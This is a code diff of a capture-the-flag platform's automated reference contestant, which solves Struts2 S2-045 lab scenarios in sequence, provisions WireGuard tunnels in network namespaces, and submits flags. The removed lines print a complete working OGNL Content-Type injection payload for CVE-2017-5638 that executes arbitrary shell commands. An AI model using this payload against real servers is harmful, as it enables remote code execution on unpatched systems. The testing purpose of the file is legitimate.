@@ -1,47 +1,47 @@
-"""Deterministic reference contestant for the L1 Struts2 S2-045 scenario.
+"""Deterministic reference contestant for the S2-045 scenario family.
 
-This is fixed attack steps, not an API mock: it provisions the package through
-the real contestant endpoints, brings up the real WireGuard tunnel, exploits
-CVE-2017-5638 (S2-045) to read ``/flag``, and submits through the real submit
-endpoint with an assignment-scoped credential. It is the deterministic stand-in
-for ``e2e-platform``; ``e2e-dsh`` never falls back to it.
+It is fixed attack steps, not an API mock: it lists the team's assignments in
+ordinal order, and for each activates it, provisions the package, brings up the
+real WireGuard tunnel inside a dedicated network namespace, exploits
+CVE-2017-5638 (S2-045) to read the scenario's first flag, and submits through
+the real submit endpoint. Solving one assignment then activating the next is
+what exercises the platform's scenario switch and environment recycling. It is
+the deterministic stand-in for ``e2e-allinone``; ``e2e-dsh`` never falls back
+to it.
 """
 
 from __future__ import annotations
 
-import http.client
-import re
 import subprocess
+import sys
+import time
 from pathlib import Path
 
 from ..api import APIClient, HTTPTransport, cookie_opener
-from ..package import prepare_package
+from ..auth import team_session
+from ..netns import NetworkNamespace
+from ..package import list_assignments, prepare_package
 from ..report import sanitize
+from ..wgconf import rewrite_endpoint
 from .base import SolveContext, SolveResult
 
-# The command output is written straight to the response body by the OGNL
-# expression; ``__CMD__`` is replaced at runtime, and ``.replace`` (not
-# ``.format``) is used because the payload itself contains ``{``/``}`` map
-# literals that must survive untouched.
-S2_045_PAYLOAD = (
-    "%{(#nike='multipart/form-data')."
-    "(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)."
-    "(#_memberAccess?(#_memberAccess=#dm):"
-    "((#container=#context['com.opensymphony.xwork2.ActionContext.container'])."
-    "(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))."
-    "(#ognlUtil.getExcludedPackageNames().clear())."
-    "(#ognlUtil.getExcludedClasses().clear())."
-    "(#context.setMemberAccess(#dm))))."
-    "(#cmd='__CMD__')."
-    "(#iswin=(@java.lang.System@getProperty('os.name').toLowerCase().contains('win')))."
-    "(#cmds=(#iswin?{'cmd','/c',#cmd}:{'/bin/sh','-c',#cmd}))."
-    "(#p=new java.lang.ProcessBuilder(#cmds)).(#p.redirectErrorStream(true))."
-    "(#process=#p.start())."
-    "(#ros=(@org.apache.struts2.ServletActionContext@getResponse().getOutputStream()))."
-    "(@org.apache.commons.io.IOUtils@copy(#process.getInputStream(),#ros)).(#ros.flush())}"
-)
+# The self-contained exploit script run inside the network namespace so the HTTP
+# request traverses the namespace's wg0.
+S2_045_SCRIPT = Path(__file__).resolve().with_name("s2_045.py")
 
-_FLAG = re.compile(r"\b[0-9a-fA-F]{64}\b")
+# Each S2-045 scenario differs in two ways: the HTTP path its vulnerable entry
+# lives on (L2-edge-portal-records hides it behind an edge gateway that
+# reverse-proxies "/legacy/*"), and the file its flaglization writes the flag to.
+_SCENARIO_CONFIG = {
+    "test-L1-struts2-rce": ("/", "/flag"),
+    "test-L2-struts2-records": ("/", "/opt/cyberfield/web-flag"),
+    "test-L2-edge-portal-records": ("/legacy/", "/opt/cyberfield/portal-flag"),
+}
+
+
+def _scenario_config(display_name: str) -> tuple[str, str]:
+    """Map a scenario display name to its (entry path, flag file)."""
+    return _SCENARIO_CONFIG.get(display_name, ("/", "/flag"))
 
 
 def derive_target(wg_conf: str, *, port: int = 8080, host_offset: int = 10) -> tuple[str, int]:
@@ -64,43 +64,108 @@ def derive_target(wg_conf: str, *, port: int = 8080, host_offset: int = 10) -> t
 
 
 class ReferenceContestant:
-    def __init__(self, *, wg_timeout: float = 30.0) -> None:
+    def __init__(
+        self, *, wg_timeout: float = 30.0, ready_timeout: float = 600.0, netns_factory=NetworkNamespace
+    ) -> None:
         self.wg_timeout = wg_timeout
+        self.ready_timeout = ready_timeout
+        self._netns_factory = netns_factory
 
     def solve(self, context: SolveContext) -> SolveResult:
         try:
-            prepared = prepare_package(context.endpoints, context.team_token, context.workspace)
-            flag = self._exploit(prepared.wg_conf)
-            status, score = self._submit(
-                context.endpoints, prepared.agent_token, prepared.assignment_id, flag
-            )
-            return SolveResult(status=status, score=score)
+            client = team_session(context.endpoints, context.team_token)
+            assignments = list_assignments(context.endpoints, context.team_token, client=client)
+            total_score = 0
+            for index, assignment in enumerate(assignments):
+                assignment_id = assignment["assignment_id"]
+                # Activate switches the team's active problem to this assignment
+                # and suspends the others (releasing their environments).
+                client.post(f"/v1/contestant/assignments/{assignment_id}/activate")
+                self._wait_ready(client, assignment_id)
+                workspace = context.workspace / f"scenario-{index}"
+                workspace.mkdir(parents=True, exist_ok=True, mode=0o700)
+                prepared = prepare_package(
+                    context.endpoints, context.team_token, workspace,
+                    assignment_id=assignment_id, client=client,
+                )
+                path, flag_path = _scenario_config(assignment.get("display_name", ""))
+                try:
+                    flag = self._exploit(prepared.wg_conf, path, flag_path)
+                except Exception as exc:  # noqa: BLE001 - attach scenario context to the failure
+                    raise RuntimeError(
+                        f"scenario ordinal={index} display_name={assignment.get('display_name', 'unknown')!r}: {exc}"
+                    ) from exc
+                status, score = self._submit(
+                    context.endpoints, prepared.agent_token, prepared.assignment_id, flag
+                )
+                if status != "correct":
+                    return SolveResult(status=status, score=score)
+                total_score += score
+            return SolveResult(status="correct", score=total_score)
         except Exception as exc:  # noqa: BLE001 - a solve failure is a result, not a crash
             return SolveResult(status="error", error=sanitize(str(exc)))
 
-    def _exploit(self, wg_conf: Path) -> str:
-        target, port = derive_target(wg_conf.read_text(encoding="utf-8"))
-        subprocess.run(["wg-quick", "up", str(wg_conf)], check=True, capture_output=True, text=True)
-        try:
-            return self._run_s2_045(target, port)
-        finally:
-            subprocess.run(
-                ["wg-quick", "down", str(wg_conf)], check=False, capture_output=True, text=True
-            )
+    def _wait_ready(self, client, assignment_id: str) -> None:
+        """Poll until the assignment's environment converges to a ready outcome.
 
-    def _run_s2_045(self, host: str, port: int) -> str:
-        payload = S2_045_PAYLOAD.replace("__CMD__", "cat /flag")
-        conn = http.client.HTTPConnection(host, port, timeout=self.wg_timeout)
-        try:
-            conn.request("GET", "/", headers={"Content-Type": payload, "User-Agent": "cyberfield-e2e"})
-            resp = conn.getresponse()
-            body = resp.read().decode(errors="replace")
-        finally:
-            conn.close()
-        match = _FLAG.search(body)
-        if match is None:
-            raise RuntimeError("S2-045 exploit returned no 64-hex flag")
-        return match.group(0)
+        Activation marks an assignment active but the reconciler converges its
+        topology asynchronously; access is gated on the ready outcome, so wait
+        for it before provisioning.
+        """
+        deadline = time.monotonic() + self.ready_timeout
+        while True:
+            me = client.get("/v1/contestant/me")
+            for assignment in me.get("assignments", []):
+                if assignment.get("assignment_id") != assignment_id:
+                    continue
+                outcome = assignment.get("outcome")
+                if outcome == "ready":
+                    return
+                if outcome == "failed":
+                    raise RuntimeError(
+                        f"assignment {assignment_id} failed: "
+                        f"{assignment.get('failure_message') or ''}"
+                    )
+                break
+            if time.monotonic() >= deadline:
+                raise RuntimeError(f"timed out waiting for assignment {assignment_id} to become ready")
+            time.sleep(1.0)
+
+    def _exploit(self, wg_conf: Path, path: str = "/", flag_path: str = "/flag") -> str:
+        target, port = derive_target(wg_conf.read_text(encoding="utf-8"))
+        with self._netns_factory() as ns:
+            rewrite_endpoint(wg_conf, ns.host_ip)
+            up = ns.run(["wg-quick", "up", str(wg_conf)])
+            if up.returncode != 0:
+                detail = (up.stderr or up.stdout or "wg-quick returned a non-zero status").strip()
+                raise RuntimeError(f"wg-quick up failed: {sanitize(detail)}")
+            try:
+                result = ns.run(
+                    [sys.executable, str(S2_045_SCRIPT), target, str(port), str(self.wg_timeout), path, flag_path],
+                    timeout=self.wg_timeout + 10,
+                )
+                if result.returncode != 0:
+                    detail = (result.stderr or result.stdout or "exploit returned a non-zero status").strip()
+                    raise RuntimeError(
+                        f"S2-045 exploit failed: {sanitize(detail)}; "
+                        f"wireguard diagnostics: {self._wireguard_diagnostics(ns)}"
+                    )
+                return result.stdout.strip()
+            except subprocess.TimeoutExpired as exc:
+                raise RuntimeError(
+                    f"target timed out; wireguard diagnostics: {self._wireguard_diagnostics(ns)}"
+                ) from exc
+            finally:
+                ns.run(["wg-quick", "down", str(wg_conf)])
+
+    @staticmethod
+    def _wireguard_diagnostics(ns) -> str:
+        commands = (["wg", "show"], ["ip", "route", "show", "table", "51820"], ["ip", "rule", "show"])
+        parts: list[str] = []
+        for command in commands:
+            result = ns.run(command)
+            parts.append(f"{' '.join(command)}={result.stdout.strip() or result.stderr.strip()}")
+        return " | ".join(parts)
 
     def _submit(self, endpoints, agent_token: str, assignment_id: str, flag: str) -> tuple[str, int]:
         client = APIClient(endpoints.web, HTTPTransport(cookie_opener()))
